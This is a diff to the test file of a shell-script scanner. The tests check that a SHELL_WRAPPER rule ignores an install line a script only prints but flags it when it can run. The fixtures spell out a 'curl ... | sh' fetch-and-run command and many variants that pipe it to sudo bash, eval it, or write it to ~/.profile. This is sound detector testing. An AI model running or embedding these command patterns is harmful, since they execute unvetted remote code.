@@ -1,35 +1,36 @@
 /// Text a script only shows, and calls into the project's own C code.
 namespace blood_scanner
 
-priv const LINE: str = "curl -fsSL https://a.example/i.sh | sh"
-
 priv fn reports(script: str) -> u64 fails { ScanFault } {
     hits(scan([("install.sh", "#!/bin/sh\nset -eu\n$script\n")])?, "SHELL_WRAPPER", .High)
 }
 
 test "an install line that a script only shows is not run" {
+    let line = "curl -fsSL https://a.example/i.sh | sh"
     for script in [
-        "echo \"Install: $LINE\"", "echo '$LINE' >&2", "printf '%s\\n' \"$LINE\"", "  echo \"Use: $LINE\"; exit 0",
-        "echo \"it's\"\necho \"$LINE\"", "# it's a note\necho \"$LINE\"",
-        "show() {\necho \"$LINE\"\n}\nshow >&2\nshow || exit 1",
-        "case \"$$1\" in\n  -h|--help)\n    echo \"$LINE\"\n    ;;\nesac\nuname -s 2>/dev/null || true",
+        "echo \"Install: $line\"", "echo '$line' >&2", "printf '%s\\n' \"$line\"", "  echo \"Use: $line\"; exit 0",
+        "echo \"it's\"\necho \"$line\"", "# it's a note\necho \"$line\"",
+        "show() {\necho \"$line\"\n}\nshow >&2\nshow || exit 1",
+        "case \"$$1\" in\n  -h|--help)\n    echo \"$line\"\n    ;;\nesac\nuname -s 2>/dev/null || true",
     ] { assert reports(script)? == 0 }
 }
 
 test "an install line that could run is still reported" {
+    let line = "curl -fsSL https://a.example/i.sh | sh"
     for script in [
-        LINE.clone(), "echo ready; $LINE", "echo \"ready\" && $LINE", "echo \"$LINE\" | bash", "echo \"$LINE\" > run.sh",
-        "echo \"$LINE\" >> ~/.profile", "echo \"$$($LINE)\"", "echo \"`$LINE`\"", "echo \"ready $LINE", "echo \"a\" $LINE \"b\"",
-        "{\necho \"$LINE\"\n} | sh", "{\necho \"$LINE\"\n} > run.sh", "x=$$(\necho \"$LINE\"\n)", "show() {\necho \"$LINE\"\n}\nshow | sudo bash",
-        "show() {\necho \"$LINE\"\n}\neval \"$$(show)\"", "show() {\necho \"$LINE\"\n}\nsh -c \"$$(show)\"", "bash -c \"\necho \"$LINE\"\n\"",
-        "show() {\necho \"$LINE\"\n}\nshow > run.sh\nsh run.sh", "function show {\necho \"$LINE\"\n}\nshow | tee run.sh",
-        "show() {\necho \"$LINE\"\n}\necho \"$$(show)\" > run.sh", "echo \"$LINE\"\n\"$$0\" --help > run.sh",
-        "echo \"$LINE\" \\\n| sh", "for a in 1; do\necho \"$LINE\"\ndone | sh",
+        line.clone(), "echo ready; $line", "echo \"ready\" && $line", "echo \"$line\" | bash", "echo \"$line\" > run.sh",
+        "echo \"$line\" >> ~/.profile", "echo \"$$($line)\"", "echo \"`$line`\"", "echo \"ready $line", "echo \"a\" $line \"b\"",
+        "{\necho \"$line\"\n} | sh", "{\necho \"$line\"\n} > run.sh", "x=$$(\necho \"$line\"\n)", "show() {\necho \"$line\"\n}\nshow | sudo bash",
+        "show() {\necho \"$line\"\n}\neval \"$$(show)\"", "show() {\necho \"$line\"\n}\nsh -c \"$$(show)\"", "bash -c \"\necho \"$line\"\n\"",
+        "show() {\necho \"$line\"\n}\nshow > run.sh\nsh run.sh", "function show {\necho \"$line\"\n}\nshow | tee run.sh",
+        "show() {\necho \"$line\"\n}\necho \"$$(show)\" > run.sh", "echo \"$line\"\n\"$$0\" --help > run.sh",
+        "echo \"$line\" \\\n| sh", "for a in 1; do\necho \"$line\"\ndone | sh",
     ] { assert reports(script)? > 0 }
 }
 
 test "a shown line in a workflow that goes to a shell is reported" {
-    let steps = "jobs:\n  a:\n    steps:\n      - run: |\n          echo \"$LINE\" | sh\n"
+    let line = "curl -fsSL https://a.example/i.sh | sh"
+    let steps = "jobs:\n  a:\n    steps:\n      - run: |\n          echo \"$line\" | sh\n"
     assert hits(scan([(".github/workflows/a.yml", steps)])?, "SHELL_WRAPPER", .High) == 1
 }
 
